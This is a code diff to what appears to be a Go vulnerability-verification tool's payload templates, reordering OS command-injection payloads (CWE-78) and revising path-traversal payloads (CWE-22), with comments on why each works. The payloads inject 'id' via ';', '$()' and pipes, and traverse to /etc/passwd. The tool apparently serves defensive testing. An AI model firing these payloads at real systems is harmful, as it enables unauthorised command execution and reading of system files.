@@ -44,20 +44,31 @@ func PayloadTemplates(cwe string) []Payload {
 		}
 	case "CWE-78":
 		return []Payload{
-			// Values use a "true;"/"true |" prefix so they are valid BOTH as a
-			// standalone script (raw-command apps like testapp /exec) and as an
-			// appended suffix after a fixed command (e.g. "ping -c 1 <host>"):
-			// a leading ";" would be a POSIX syntax error when the app runs the
-			// whole parameter as the script.
+			// Values use a "true;"/"true |" prefix (or no shell metacharacter
+			// at all) so they are valid BOTH as a standalone script
+			// (raw-command apps like testapp /exec) and as an appended suffix
+			// after a fixed command (e.g. "ping -c 1 <host>"): a leading ";"
+			// would be a POSIX syntax error when the app runs the whole
+			// parameter as the script, and a "true;"-prefixed value is a
+			// single bogus program name for no-shell exec(String) apps
+			// (Runtime.exec("true; id") -> "Cannot run program \"true;\"").
+			// cwe78-echo-plain is FIRST because payloads[0] doubles as the
+			// baseline: "echo <token>-iast" executes in every app shape.
+			{ID: "cwe78-echo-plain", Value: "echo " + tokenMarker + "-iast #", Notes: []string{"no shell metacharacters: valid for no-shell exec(String) and sh -c alike; baseline + output-diff variant"}, Expect: "response-diff"},
 			{ID: "cwe78-shell-id", Value: "true; id #" + tokenMarker, Notes: []string{"shell eval then id; expect uid= in body"}, Expect: "response-diff"},
 			{ID: "cwe78-subshell", Value: "true; $(id) #" + tokenMarker, Notes: []string{"command substitution"}, Expect: "response-diff"},
-			{ID: "cwe78-echo", Value: "true; echo " + tokenMarker + "-iast #", Notes: []string{"output-diff variant: token echoed into body, guaranteed body difference vs baseline"}, Expect: "response-diff"},
 			{ID: "cwe78-pipe", Value: "true | id #" + tokenMarker, Notes: []string{"pipe variant"}, Expect: "response-diff"},
 		}
 	case "CWE-22":
 		return []Payload{
 			{ID: "cwe22-passwd", Value: "../../../../etc/passwd", Notes: []string{"expect root: marker in body"}, Expect: "response-diff"},
-			{ID: "cwe22-tok", Value: "../../tmp/vt-" + tokenMarker + ".conf", Notes: []string{"nonexistent unique file — sink ctor records param with token even on open failure"}, Expect: "sink"},
+			// The daemon pre-plants a token-named marker file at
+			// /verifier-out/vt-<token>.conf (the rw run-dir mount), so an
+			// existing-path traversal carries the token in the sink param AND
+			// in the response body. A nonexistent token path would die at the
+			// app's exists() guard before the sink call (java-sec-code
+			// PathTraversal lesson).
+			{ID: "cwe22-tok", Value: "/verifier-out/vt-" + tokenMarker + ".conf", Notes: []string{"token-named marker file: sink ctor records param with token; body echoes marker"}, Expect: "sink"},
 			{ID: "cwe22-enc", Value: "..%2f..%2f..%2fetc%2fpasswd", Notes: []string{"URL-encoded traversal; server-side decode dependent"}, Expect: "response-diff"},
 		}
 	case "CWE-918":
